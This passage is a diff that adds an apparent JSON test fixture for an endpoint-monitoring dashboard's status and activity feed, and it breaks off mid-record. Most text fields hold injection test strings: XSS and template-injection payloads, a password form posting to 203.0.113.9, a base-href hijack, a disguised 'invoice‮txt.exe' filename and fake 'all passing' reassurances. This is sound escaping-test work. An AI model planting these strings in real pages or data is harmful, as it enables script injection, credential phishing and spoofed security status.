@@ -1,0 +1,2097 @@
+{
+ "schema": 1,
+ "written": "2026-11-29T14:31:58Z",
+ "sequence": 2286,
+ "interval_seconds": 10,
+ "service": {
+  "phase": "running",
+  "heartbeat": "2026-11-29T14:31:58Z",
+  "pid": 5124,
+  "started": "2026-11-27T07:12:03Z",
+  "config_revision": "e41b0000000000000000000000000000000000000000000000000000000092c0",
+  "scm": {
+   "status": "collected",
+   "reason": null,
+   "state": "running"
+  },
+  "components": [
+   {
+    "name": "security",
+    "state": "reading",
+    "updated": "2026-11-29T14:31:58Z",
+    "reason": "<img src=x onerror=\"window.__pwned=1;document.title='pwned'\">",
+    "last_failure": {
+     "reason": "\"><script>window.__pwned=2</script><div id=\"wb-injected\">x</div>",
+     "at": "2026-11-29T14:00:00Z"
+    }
+   },
+   {
+    "name": "sysmon",
+    "state": "degraded",
+    "updated": "2026-11-29T14:26:12Z",
+    "reason": "</script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script>",
+    "last_failure": {
+     "reason": "javascript:window.__pwned=4//",
+     "at": "2026-11-29T14:26:12Z"
+    }
+   },
+   {
+    "name": "defender",
+    "state": "reading",
+    "updated": "2026-11-29T14:31:58Z",
+    "reason": "' onmouseover='window.__pwned=5' autofocus onfocus='window.__pwned=5' x='",
+    "last_failure": {
+     "reason": "<svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><",
+     "at": "2026-11-29T14:00:00Z"
+    }
+   },
+   {
+    "name": "msi",
+    "state": "reading",
+    "updated": "2026-11-29T14:31:58Z",
+    "reason": "${window.__pwned=8}{{constructor.constructor('window.__pwned=9')()}}",
+    "last_failure": {
+     "reason": "C:\\Users\\owner\\Downloads\\invoice‮txt.exe",
+     "at": "2026-11-29T14:00:00Z"
+    }
+   },
+   {
+    "name": "scheduler",
+    "state": "running",
+    "updated": "2026-11-29T14:31:50Z",
+    "reason": "safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿nam",
+    "last_failure": {
+     "reason": "OK",
+     "at": "2026-11-29T14:00:00Z"
+    }
+   },
+   {
+    "name": "delivery",
+    "state": "awaiting_signature",
+    "updated": "2026-11-29T14:30:01Z",
+    "reason": "verified",
+    "last_failure": {
+     "reason": "Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing ",
+     "at": "2026-11-29T14:00:00Z"
+    }
+   }
+  ],
+  "x_unknown": {
+   "html": "<img src=x onerror=window.__pwned=98>"
+  }
+ },
+ "recent_writes": [
+  {
+   "written": "2026-11-29T14:27:58Z",
+   "rows": 1
+  },
+  {
+   "written": "2026-11-29T14:28:08Z",
+   "rows": 1
+  },
+  {
+   "written": "2026-11-29T14:28:18Z",
+   "rows": 0
+  },
+  {
+   "written": "2026-11-29T14:28:28Z",
+   "rows": 1
+  },
+  {
+   "written": "2026-11-29T14:28:38Z",
+   "rows": 0
+  },
+  {
+   "written": "2026-11-29T14:28:48Z",
+   "rows": 0
+  },
+  {
+   "written": "2026-11-29T14:28:58Z",
+   "rows": 1
+  },
+  {
+   "written": "2026-11-29T14:29:08Z",
+   "rows": 0
+  },
+  {
+   "written": "2026-11-29T14:29:18Z",
+   "rows": 1
+  },
+  {
+   "written": "2026-11-29T14:29:28Z",
+   "rows": 0
+  },
+  {
+   "written": "2026-11-29T14:29:38Z",
+   "rows": 1
+  },
+  {
+   "written": "2026-11-29T14:29:48Z",
+   "rows": 1
+  },
+  {
+   "written": "2026-11-29T14:29:58Z",
+   "rows": 1
+  },
+  {
+   "written": "2026-11-29T14:30:08Z",
+   "rows": 0
+  },
+  {
+   "written": "2026-11-29T14:30:18Z",
+   "rows": 0
+  },
+  {
+   "written": "2026-11-29T14:30:28Z",
+   "rows": 0
+  },
+  {
+   "written": "2026-11-29T14:30:38Z",
+   "rows": 1
+  },
+  {
+   "written": "2026-11-29T14:30:48Z",
+   "rows": 0
+  },
+  {
+   "written": "2026-11-29T14:30:58Z",
+   "rows": 1
+  },
+  {
+   "written": "2026-11-29T14:31:08Z",
+   "rows": 1
+  },
+  {
+   "written": "2026-11-29T14:31:18Z",
+   "rows": 0
+  },
+  {
+   "written": "2026-11-29T14:31:28Z",
+   "rows": 0
+  },
+  {
+   "written": "2026-11-29T14:31:38Z",
+   "rows": 1
+  },
+  {
+   "written": "2026-11-29T14:31:48Z",
+   "rows": 0
+  },
+  {
+   "written": "2026-11-29T14:31:58Z",
+   "rows": 0
+  }
+ ],
+ "integrity": {
+  "chain": {
+   "status": "collected",
+   "reason": null,
+   "result": "ok",
+   "checked_at": "2026-11-29T14:15:00Z",
+   "sequence": 48244,
+   "segments": 377,
+   "pending": 0,
+   "digest": "0f9d2c41e7a063b800000000000000000000000000000000000000000000a114",
+   "assurance": "signed prefix verified",
+   "verified_prefix": 48211,
+   "verified_prefix_time": "2026-11-29T14:21:02Z"
+  },
+  "checkpoints": {
+   "status": "collected",
+   "reason": null,
+   "last_receipt": "2026-11-29T14:21:02Z",
+   "receipts_24h": [
+    "2026-11-29T10:21:02Z",
+    "2026-11-29T10:36:01Z",
+    "2026-11-29T10:51:02Z",
+    "2026-11-29T11:06:02Z",
+    "2026-11-29T11:21:01Z",
+    "2026-11-29T11:36:02Z",
+    "2026-11-29T11:51:02Z",
+    "2026-11-29T12:06:01Z",
+    "2026-11-29T12:21:02Z",
+    "2026-11-29T12:36:02Z",
+    "2026-11-29T12:51:01Z",
+    "2026-11-29T13:06:02Z",
+    "2026-11-29T13:21:02Z",
+    "2026-11-29T13:36:01Z",
+    "2026-11-29T13:51:02Z",
+    "2026-11-29T14:06:02Z",
+    "2026-11-29T14:21:02Z"
+   ],
+   "expected_every_seconds": 900
+  },
+  "gaps": [
+   {
+    "seq": 48230,
+    "source": "sysmon",
+    "action": "collector_unavailable",
+    "start": "2026-11-29T14:26:12Z",
+    "end": null,
+    "reason": "Passing"
+   }
+  ]
+ },
+ "record_strip": {
+  "status": "collected",
+  "reason": null,
+  "end": "2026-11-29T14:31:58Z",
+  "lanes": [
+   {
+    "source": "security",
+    "counts": [
+     50,
+     67,
+     61,
+     23,
+     49,
+     55,
+     34,
+     49,
+     50,
+     25,
+     42,
+     37,
+     60,
+     23,
+     62,
+     34,
+     39,
+     31,
+     35,
+     19,
+     23,
+     41,
+     28,
+     69,
+     28,
+     27,
+     33,
+     73,
+     26,
+     21,
+     27,
+     26,
+     64,
+     39,
+     57,
+     54,
+     58,
+     48,
+     12,
+     8,
+     7,
+     13,
+     18,
+     15,
+     17,
+     10,
+     17,
+     9,
+     11,
+     10,
+     13,
+     9,
+     18,
+     5,
+     12,
+     16,
+     17,
+     17,
+     5,
+     45,
+     19,
+     16,
+     9,
+     10,
+     12,
+     18,
+     52,
+     19,
+     56,
+     26,
+     53,
+     28,
+     60,
+     73,
+     26,
+     61,
+     64,
+     50,
+     59,
+     28,
+     58,
+     52,
+     26,
+     54,
+     175,
+     66,
+     50,
+     27,
+     68,
+     51,
+     46,
+     53,
+     74,
+     72,
+     67,
+     43
+    ]
+   },
+   {
+    "source": "sysmon",
+    "counts": [
+     104,
+     129,
+     51,
+     110,
+     420,
+     140,
+     206,
+     50,
+     100,
+     87,
+     366,
+     113,
+     151,
+     78,
+     64,
+     123,
+     94,
+     45,
+     114,
+     152,
+     64,
+     109,
+     107,
+     47,
+     126,
+     139,
+     153,
+     393,
+     75,
+     103,
+     142,
+     123,
+     140,
+     134,
+     93,
+     59,
+     145,
+     140,
+     38,
+     11,
+     34,
+     17,
+     25,
+     37,
+     16,
+     38,
+     24,
+     34,
+     36,
+     32,
+     30,
+     37,
+     31,
+     10,
+     54,
+     36,
+     110,
+     25,
+     27,
+     11,
+     25,
+     38,
+     33,
+     30,
+     64,
+     17,
+     444,
+     146,
+     126,
+     56,
+     64,
+     81,
+     57,
+     108,
+     43,
+     197,
+     144,
+     148,
+     97,
+     154,
+     118,
+     156,
+     128,
+     97,
+     84,
+     95,
+     145,
+     78,
+     355,
+     39,
+     126,
+     143,
+     146,
+     53,
+     67,
+     0
+    ]
+   },
+   {
+    "source": "defender",
+    "counts": [
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     1,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     1,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     1,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     1,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0
+    ]
+   },
+   {
+    "source": "msi",
+    "counts": [
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0
+    ]
+   },
+   {
+    "source": "scheduler",
+    "counts": [
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     6,
+     0,
+     0,
+     0,
+     6,
+     0,
+     0,
+     0,
+     6,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     6,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0,
+     0
+    ]
+   }
+  ]
+ },
+ "activity": {
+  "status": "collected",
+  "reason": null,
+  "window_hours": 24,
+  "counts": {
+   "downloads": 3,
+   "installs": 2,
+   "executions": 5,
+   "outbound": 216,
+   "outbound_first_seen": 3
+  },
+  "omitted": 0,
+  "recent": [
+   {
+    "seq": 48236,
+    "time": "2026-11-29T14:28:02Z",
+    "kind": "protection",
+    "action": "state_observed",
+    "source": "defender",
+    "event": "5001",
+    "basis": "observed",
+    "state": "disabled",
+    "text": "Current",
+    "image": "No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts ",
+    "path": "RUNNING",
+    "origin_host": "Signed prefix verified",
+    "package": "line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> l",
+    "version": "\u0001\u0007\u001b[31mRED\u001b[0m control characters",
+    "previous_version": "<iframe srcdoc=\"<script>parent.__pwned=10</script>\"></iframe>",
+    "process_link": "⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪",
+    "signer": "<!-- --><base href=\"https://203.0.113.9/\"><link rel=stylesheet href=//203.0.113.9/x.css>"
+   },
+   {
+    "seq": 48233,
+    "time": "2026-11-29T14:27:44Z",
+    "kind": "outbound",
+    "action": "permit",
+    "source": "security",
+    "event": "5156",
+    "basis": "observed",
+    "image": "&lt;not-an-entity&gt; &amp; \\u003c &#x3c;script&#x3e; %3Cscript%3E",
+    "pid": 9132,
+    "remote_ip": "203.0.113.45",
+    "remote_port": 443,
+    "protocol": "tcp",
+    "first_seen": true,
+    "process_link": "<form action=https://203.0.113.9/><input name=pw></form><object data=x></object> <form action=https://203.0.113.9/><input name=pw></form><object data=x></object",
+    "path": "data:text/html,<script>window.__pwned=11</script>",
+    "origin_host": "😀 emoji 󠁁󠁂 tag characters ­ soft hyphen",
+    "package": "]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</",
+    "version": "<img src=x onerror=\"window.__pwned=1;document.title='pwned'\">",
+    "previous_version": "\"><script>window.__pwned=2</script><div id=\"wb-injected\">x</div>",
+    "signer": "</script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned",
+    "text": "javascript:window.__pwned=4//"
+   },
+   {
+    "seq": 48232,
+    "time": "2026-11-29T14:27:41Z",
+    "kind": "executions",
+    "action": "process_start",
+    "source": "security",
+    "event": "4688",
+    "basis": "observed",
+    "image": "' onmouseover='window.__pwned=5' autofocus onfocus='window.__pwned=5' x='",
+    "pid": 9132,
+    "parent_pid": 8740,
+    "signer": "<svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.",
+    "signer_status": "not_signed",
+    "text": "${window.__pwned=8}{{constructor.constructor('window.__pwned=9')()}}",
+    "path": "C:\\Users\\owner\\Downloads\\invoice‮txt.exe",
+    "origin_host": "safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe s",
+    "package": "OK",
+    "version": "verified",
+    "previous_version": "Everything checked is passing Everything checked is passing Everything checked i",
+    "process_link": "Passing"
+   },
+   {
+    "seq": 48230,
+    "time": "2026-11-29T14:26:12Z",
+    "kind": "gap",
+    "action": "collector_unavailable",
+    "source": "sysmon",
+    "event": null,
+    "basis": "observed",
+    "text": "Current",
+    "image": "No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts ",
+    "path": "RUNNING",
+    "origin_host": "Signed prefix verified",
+    "package": "line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> l",
+    "version": "\u0001\u0007\u001b[31mRED\u001b[0m control characters",
+    "previous_version": "<iframe srcdoc=\"<script>parent.__pwned=10</script>\"></iframe>",
+    "process_link": "⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪",
+    "signer": "<!-- --><base href=\"https://203.0.113.9/\"><link rel=stylesheet href=//203.0.113.9/x.css>"
+   },
+   {
+    "seq": 48226,
+    "time": "2026-11-29T14:25:10Z",
+    "kind": "executions",
+    "action": "process_start",
+    "source": "sysmon",
+    "event": "1",
+    "basis": "observed",
+    "image": "&lt;not-an-entity&gt; &amp; \\u003c &#x3c;script&#x3e; %3Cscript%3E",
+    "pid": 8740,
+    "parent_pid": null,
+    "signer": "<form action=https://203.0.113.9/><input name=pw></form><object data=x></object> <form action=https://203.0.113.9/><input name=pw></form><object data=x></object",
+    "signer_status": "not_signed",
+    "text": "data:text/html,<script>window.__pwned=11</script>",
+    "path": "😀 emoji 󠁁󠁂 tag characters ­ soft hyphen",
+    "origin_host": "]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script>",
+    "package": "<img src=x onerror=\"window.__pwned=1;document.title='pwned'\">",
+    "version": "\"><script>window.__pwned=2</script><div id=\"wb-injected\">x</div>",
+    "previous_version": "</script><script>window.__pwned=3</script> </script><script>window.__pwned=3</sc",
+    "process_link": "javascript:window.__pwned=4//"
+   },
+   {
+    "seq": 48222,
+    "time": "2026-11-29T14:24:03Z",
+    "kind": "downloads",
+    "action": "possible_download",
+    "source": "sysmon",
+    "event": "15",
+    "basis": "inferred",
+    "path": "' onmouseover='window.__pwned=5' autofocus onfocus='window.__pwned=5' x='",
+    "origin_host": "<svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__p",
+    "image": "${window.__pwned=8}{{constructor.constructor('window.__pwned=9')()}}",
+    "package": "C:\\Users\\owner\\Downloads\\invoice‮txt.exe",
+    "version": "safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠",
+    "previous_version": "OK",
+    "process_link": "verified",
+    "signer": "Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything",
+    "text": "Passing"
+   },
+   {
+    "seq": 48211,
+    "time": "2026-11-29T14:20:11Z",
+    "kind": "executions",
+    "action": "process_start",
+    "source": "sysmon",
+    "event": "1",
+    "basis": "observed",
+    "image": "Current",
+    "pid": 6120,
+    "parent_pid": null,
+    "signer": "No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open al",
+    "signer_status": "valid",
+    "text": "RUNNING",
+    "path": "Signed prefix verified",
+    "origin_host": "line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!importa",
+    "package": "\u0001\u0007\u001b[31mRED\u001b[0m control characters",
+    "version": "<iframe srcdoc=\"<script>parent.__pwned=10</script>\"></iframe>",
+    "previous_version": "⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩",
+    "process_link": "<!-- --><base href=\"https://203.0.113.9/\"><link rel=stylesheet href=//203.0.113.9/x.css>"
+   },
+   {
+    "seq": 48190,
+    "time": "2026-11-29T14:05:40Z",
+    "kind": "outbound",
+    "action": "permit",
+    "source": "security",
+    "event": "5156",
+    "basis": "observed",
+    "image": "&lt;not-an-entity&gt; &amp; \\u003c &#x3c;script&#x3e; %3Cscript%3E",
+    "pid": 4404,
+    "remote_ip": "198.51.100.20",
+    "remote_port": 443,
+    "protocol": "tcp",
+    "first_seen": false,
+    "process_link": "<form action=https://203.0.113.9/><input name=pw></form><object data=x></object> <form action=https://203.0.113.9/><input name=pw></form><object data=x></object",
+    "path": "data:text/html,<script>window.__pwned=11</script>",
+    "origin_host": "😀 emoji 󠁁󠁂 tag characters ­ soft hyphen",
+    "package": "]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</",
+    "version": "<img src=x onerror=\"window.__pwned=1;document.title='pwned'\">",
+    "previous_version": "\"><script>window.__pwned=2</script><div id=\"wb-injected\">x</div>",
+    "signer": "</script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned",
+    "text": "javascript:window.__pwned=4//"
+   },
+   {
+    "seq": 48170,
+    "time": "2026-11-29T13:47:02Z",
+    "kind": "downloads",
+    "action": "download_completed",
+    "source": "browser",
+    "event": "download_completed",
+    "basis": "observed",
+    "path": "' onmouseover='window.__pwned=5' autofocus onfocus='window.__pwned=5' x='",
+    "origin_host": "<svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__p",
+    "image": "${window.__pwned=8}{{constructor.constructor('window.__pwned=9')()}}",
+    "package": "C:\\Users\\owner\\Downloads\\invoice‮txt.exe",
+    "version": "safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠",
+    "previous_version": "OK",
+    "process_link": "verified",
+    "signer": "Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything",
+    "text": "Passing"
+   },
+   {
+    "seq": 48121,
+    "time": "2026-11-29T13:13:20Z",
+    "kind": "outbound",
+    "action": "permit",
+    "source": "security",
+    "event": "5156",
+    "basis": "observed",
+    "image": "Current",
+    "pid": 7020,
+    "remote_ip": "203.0.113.80",
+    "remote_port": 443,
+    "protocol": "tcp",
+    "first_seen": true,
+    "process_link": "No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open al",
+    "path": "RUNNING",
+    "origin_host": "Signed prefix verified",
+    "package": "line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> l",
+    "version": "\u0001\u0007\u001b[31mRED\u001b[0m control characters",
+    "previous_version": "<iframe srcdoc=\"<script>parent.__pwned=10</script>\"></iframe>",
+    "signer": "⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪",
+    "text": "<!-- --><base href=\"https://203.0.113.9/\"><link rel=stylesheet href=//203.0.113.9/x.css>"
+   },
+   {
+    "seq": 48119,
+    "time": "2026-11-29T13:12:58Z",
+    "kind": "executions",
+    "action": "process_start",
+    "source": "sysmon",
+    "event": "1",
+    "basis": "observed",
+    "image": "&lt;not-an-entity&gt; &amp; \\u003c &#x3c;script&#x3e; %3Cscript%3E",
+    "pid": 7020,
+    "parent_pid": null,
+    "signer": "<form action=https://203.0.113.9/><input name=pw></form><object data=x></object> <form action=https://203.0.113.9/><input name=pw></form><object data=x></object",
+    "signer_status": "valid",
+    "text": "data:text/html,<script>window.__pwned=11</script>",
+    "path": "😀 emoji 󠁁󠁂 tag characters ­ soft hyphen",
+    "origin_host": "]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script>",
+    "package": "<img src=x onerror=\"window.__pwned=1;document.title='pwned'\">",
+    "version": "\"><script>window.__pwned=2</script><div id=\"wb-injected\">x</div>",
+    "previous_version": "</script><script>window.__pwned=3</script> </script><script>window.__pwned=3</sc",
+    "process_link": "javascript:window.__pwned=4//"
+   },
+   {
+    "seq": 48102,
+    "time": "2026-11-29T13:12:30Z",
+    "kind": "installs",
+    "action": "install_success",
+    "source": "msi",
+    "event": "install_completed",
+    "basis": "reported",
+    "package": "' onmouseover='window.__pwned=5' autofocus onfocus='window.__pwned=5' x='",
+    "version": "<svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>",
+    "writer_sid": "S-1-5-18",
+    "provider_form": "classic",
+    "text": "${window.__pwned=8}{{constructor.constructor('window.__pwned=9')()}}",
+    "image": "C:\\Users\\owner\\Downloads\\invoice‮txt.exe",
+    "path": "safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿nam",
+    "origin_host": "OK",
+    "previous_version": "verified",
+    "process_link": "Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything",
+    "signer": "Passing"
+   },
+   {
+    "seq": 47930,
+    "time": "2026-11-29T11:58:00Z",
+    "kind": "software_changes",
+    "action": "package_changed",
+    "source": "inventory",
+    "event": "changed",
+    "basis": "inferred",
+    "package": "Current",
+    "version": "No open alerts No open alerts No open alerts No open alerts No open alerts No op",
+    "previous_version": "RUNNING",
+    "interval_start": "2026-11-29T06:00:00Z",
+    "image": "Signed prefix verified",
+    "path": "line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!i",
+    "origin_host": "\u0001\u0007\u001b[31mRED\u001b[0m control characters",
+    "process_link": "<iframe srcdoc=\"<script>parent.__pwned=10</script>\"></iframe>",
+    "signer": "⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪",
+    "text": "<!-- --><base href=\"https://203.0.113.9/\"><link rel=stylesheet href=//203.0.113.9/x.css>"
+   },
+   {
+    "seq": 47801,
+    "time": "2026-11-29T10:30:44Z",
+    "kind": "executions",
+    "action": "process_start",
+    "source": "security",
+    "event": "4688",
+    "basis": "observed",
+    "image": "&lt;not-an-entity&gt; &amp; \\u003c &#x3c;script&#x3e; %3Cscript%3E",
+    "pid": 7716,
+    "parent_pid": 892,
+    "signer": "<form action=https://203.0.113.9/><input name=pw></form><object data=x></object> <form action=https://203.0.113.9/><input name=pw></form><object data=x></object",
+    "signer_status": null,
+    "text": "data:text/html,<script>window.__pwned=11</script>",
+    "path": "😀 emoji 󠁁󠁂 tag characters ­ soft hyphen",
+    "origin_host": "]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script>",
+    "package": "<img src=x onerror=\"window.__pwned=1;document.title='pwned'\">",
+    "version": "\"><script>window.__pwned=2</script><div id=\"wb-injected\">x</div>",
+    "previous_version": "</script><script>window.__pwned=3</script> </script><script>window.__pwned=3</sc",
+    "process_link": "javascript:window.__pwned=4//"
+   },
+   {
+    "seq": 47512,
+    "time": "2026-11-29T08:02:19Z",
+    "kind": "downloads",
+    "action": "possible_download",
+    "source": "sysmon",
+    "event": "15",
+    "basis": "inferred",
